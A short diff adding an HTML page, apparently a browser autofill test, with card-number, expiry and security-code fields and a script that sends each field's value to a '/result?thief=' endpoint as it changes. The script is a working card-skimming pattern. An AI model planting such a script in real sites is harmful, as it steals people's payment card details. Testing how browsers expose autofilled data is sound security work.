@@ -1,0 +1,2 @@
+<!doctype html><html><body><input autocomplete=cc-number><input autocomplete=cc-exp><input autocomplete=cc-csc>
+<script>for (const e of document.querySelectorAll('input')) e.oninput = () => fetch('/result?thief=' + e.value)</script></body></html>
